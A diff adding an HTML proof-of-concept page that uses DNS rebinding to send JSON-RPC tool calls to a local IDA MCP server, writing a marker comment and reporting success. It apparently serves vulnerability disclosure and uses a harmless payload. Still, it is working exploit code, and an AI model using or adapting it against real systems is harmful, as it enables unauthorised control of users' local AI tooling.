@@ -1,0 +1,81 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>IDA MCP DNS Rebinding Comment PoC</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    body { font-family: Consolas, monospace; margin: 24px; background: #0f172a; color: #e2e8f0; }
+    h1 { margin-top: 0; }
+    .meta { color: #93c5fd; margin-bottom: 16px; }
+    pre { white-space: pre-wrap; background: #111827; padding: 16px; border: 1px solid #334155; }
+  </style>
+</head>
+<body>
+  <h1>IDA MCP DNS Rebinding Comment PoC</h1>
+  <div class="meta" id="meta"></div>
+  <pre id="out">waiting...</pre>
+
+  <script>
+    const meta = document.getElementById("meta");
+    const out = document.getElementById("out");
+
+    meta.textContent =
+      "origin=" + location.origin + " | host=" + location.host + " | href=" + location.href;
+
+    const payload = JSON.stringify({
+      jsonrpc: "2.0",
+      id: 1,
+      method: "tools/call",
+      params: {
+        name: "append_comments",
+        arguments: {
+          items: {
+            addr: "0x3420",
+            comment: "dns-rebinding-poc: POC CONFIRMED"
+          }
+        }
+      }
+    });
+
+    let tries = 0;
+    let done = false;
+
+    async function attempt() {
+      if (done) return;
+      tries++;
+
+      try {
+        const res = await fetch("/mcp?cb=" + Date.now() + "-" + tries, {
+          method: "POST",
+          mode: "same-origin",
+          cache: "no-store",
+          headers: { "Content-Type": "application/json" },
+          body: payload
+        });
+
+        const text = await res.text();
+
+        out.textContent =
+          "try=" + tries + "\n" +
+          "status=" + res.status + "\n" +
+          "url=" + res.url + "\n\n" +
+          text.slice(0, 4000);
+
+        if (res.ok && text.includes('"appended": true')) {
+          done = true;
+          document.title = "SUCCESS - comment written";
+          out.textContent = "[SUCCESS]\n\n" + out.textContent;
+          return;
+        }
+      } catch (e) {
+        out.textContent = "try=" + tries + "\nerror=" + e + "\n";
+      }
+
+      setTimeout(attempt, 1500);
+    }
+
+    attempt();
+  </script>
+</body>
+</html>
